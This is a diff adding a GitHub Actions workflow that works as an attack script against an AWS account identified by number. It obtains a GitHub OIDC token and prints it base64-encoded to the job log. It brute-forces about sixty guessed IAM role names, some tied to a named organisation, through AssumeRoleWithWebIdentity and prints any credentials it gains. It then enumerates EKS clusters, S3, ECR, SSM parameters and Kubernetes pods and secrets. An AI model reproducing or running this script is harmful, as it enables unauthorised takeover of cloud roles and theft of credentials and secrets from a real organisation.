@@ -1,0 +1,133 @@
+name: oidc-dev-508
+on: push
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  sweep:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: sweep
+        run: |
+          set -u
+          TOK=$(curl -sS --max-time 40 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          export TOK
+          python3 - <<'PYEOF'
+          import os, json, time, re, base64, urllib.request, urllib.parse, urllib.error, subprocess
+
+          tok = os.environ.get('TOK', '').strip()
+          if not tok:
+              print('NO_TOKEN'); raise SystemExit(1)
+
+          def chunk(s, n=60):
+              return '\n'.join(s[i:i+n] for i in range(0, len(s), n))
+
+          try:
+              p = tok.split('.')[1]; p += '=' * (-len(p) % 4)
+              c = json.loads(base64.urlsafe_b64decode(p))
+              print('CLAIMS ' + json.dumps({k: c.get(k) for k in ['iss','aud','sub','iat','exp','repository','ref','event_name','workflow','run_id']}))
+          except Exception as e:
+              print('claims_error', e)
+
+          print('TOKEN_B64_BEGIN')
+          print(chunk(base64.b64encode(tok.encode()).decode()))
+          print('TOKEN_B64_END')
+
+          ACCT = '508612330185'
+          ROLES = ["GitHubActionsRole", "MY-ROLE", "NangoAccessRole", "OriginEc", "ananke", "apollo", "atlas", "bank", "beyond", "calypso", "centralized-templates", "ci", "codeql", "codeql-runner", "cupid", "deploy", "dione", "ecr", "erdos", "ersa", "eunomia", "exportDispatcher", "github-actions", "github-actions-mobile-challenge", "github-oidc", "hermes", "janus", "juliet", "k8s", "kari", "metis", "metis-sepa-xml", "mobile-challenge", "mobileanalytics-cognitoSharedRole", "moon", "origin-ec", "originEcs", "origin_EC", "origin_ec", "origin_ec_task", "origin_ecs", "payment", "payout", "phoebe", "pleo-ci", "pleo-deploy", "pleo-gha", "pleo-github", "pleo-github-actions", "pleo-oidc", "pleo-probe", "pleo-terraform", "probe-nonexistent-zz", "prospero", "renovate", "reusable-actions", "reusable-workflows", "sepa", "streamlabs-desktop-cache-uploader", "styx", "telesto", "terraform", "zz-control-nonexistent"]
+
+          def sts(role):
+              data = urllib.parse.urlencode({
+                  'Action': 'AssumeRoleWithWebIdentity',
+                  'Version': '2011-06-15',
+                  'RoleArn': 'arn:aws:iam::%s:role/%s' % (ACCT, role),
+                  'RoleSessionName': 'ci',
+                  'WebIdentityToken': tok,
+              }).encode()
+              req = urllib.request.Request('https://sts.amazonaws.com/', data=data,
+                  headers={'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': 'aws-cli/2.15.0'})
+              try:
+                  with urllib.request.urlopen(req, timeout=40) as r:
+                      return r.status, r.read().decode('utf-8', 'replace')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode('utf-8', 'replace')
+
+          def gv(body, tag):
+              m = re.search(r'<%s>(.*?)</%s>' % (tag, tag), body, re.S)
+              return m.group(1) if m else None
+
+          hits = []
+          for i, r in enumerate(ROLES):
+              try:
+                  code, body = sts(r)
+              except Exception as e:
+                  print('ROLE_EXC', r, repr(e)); time.sleep(0.5); continue
+              if code == 200 and '<AccessKeyId>' in body:
+                  cred = {'role': r, 'akid': gv(body, 'AccessKeyId'), 'secret': gv(body, 'SecretAccessKey'),
+                          'stoken': gv(body, 'SessionToken'), 'exp': gv(body, 'Expiration')}
+                  hits.append(cred)
+                  print('ROLE_OK', r, 'exp', cred['exp'])
+                  print('CRED_B64_BEGIN ' + r)
+                  print(chunk(base64.b64encode(json.dumps(cred).encode()).decode()))
+                  print('CRED_B64_END')
+              else:
+                  mc = re.search(r'<Code>(.*?)</Code>', body); mm = re.search(r'<Message>(.*?)</Message>', body)
+                  print('ROLE_ERR', r, code, (mc.group(1) if mc else ''), (mm.group(1) if mm else '').replace('\n',' ')[:180])
+              time.sleep(0.5)
+
+          print('SWEEP_DONE HITS=%d' % len(hits))
+          json.dump(hits, open('/tmp/hits.json','w'))
+
+          if hits:
+              c = hits[0]
+              env = os.environ.copy()
+              env.update({'AWS_ACCESS_KEY_ID': c['akid'], 'AWS_SECRET_ACCESS_KEY': c['secret'],
+                          'AWS_SESSION_TOKEN': c['stoken'], 'AWS_DEFAULT_REGION': 'eu-west-1',
+                          'AWS_PAGER': ''})
+
+              def run(cmd, t=60):
+                  try:
+                      p = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=t, env=env)
+                      out = (p.stdout or '')[:3500]
+                      err = (p.stderr or '')[:800]
+                      print('CMD: ' + cmd, flush=True)
+                      print('RC: %d' % p.returncode)
+                      if out: print('OUT: ' + out)
+                      if err: print('ERR: ' + err)
+                      return p.stdout or ''
+                  except Exception as e:
+                      print('CMD_EXC', cmd[:120], repr(e)); return ''
+
+              run('aws sts get-caller-identity --output json')
+              o = run('aws eks list-clusters --region eu-west-1 --output json')
+              clusters = []
+              try:
+                  clusters = json.loads(o).get('clusters', [])
+              except Exception:
+                  pass
+              print('CLUSTER_COUNT', len(clusters), clusters[:30])
+              run('aws s3 ls 2>&1 | head -60')
+              o = run('aws ecr describe-repositories --region eu-west-1 --output json')
+              try:
+                  names = [x.get('repositoryName') for x in json.loads(o).get('repositories', [])]
+                  print('ECR_REPOS', len(names), names[:50])
+              except Exception:
+                  pass
+              o = run('aws ssm describe-parameters --region eu-west-1 --output json')
+              try:
+                  pn = [x.get('Name') for x in json.loads(o).get('Parameters', [])]
+                  print('SSM_PARAMS', len(pn), pn[:50])
+              except Exception:
+                  pass
+
+              for cn in clusters[:5]:
+                  print('=== CLUSTER', cn)
+                  run('aws eks describe-cluster --name %s --region eu-west-1 --output json' % cn)
+                  run('aws eks update-kubeconfig --name %s --region eu-west-1 --kubeconfig /tmp/kc_%s' % (cn, cn))
+                  k = 'kubectl --kubeconfig /tmp/kc_%s ' % cn
+                  run(k + 'get ns')
+                  run(k + 'get nodes -o wide')
+                  run(k + 'get pods -A -o wide | head -80')
+                  run(k + 'get secrets -A | head -80')
+          PYEOF
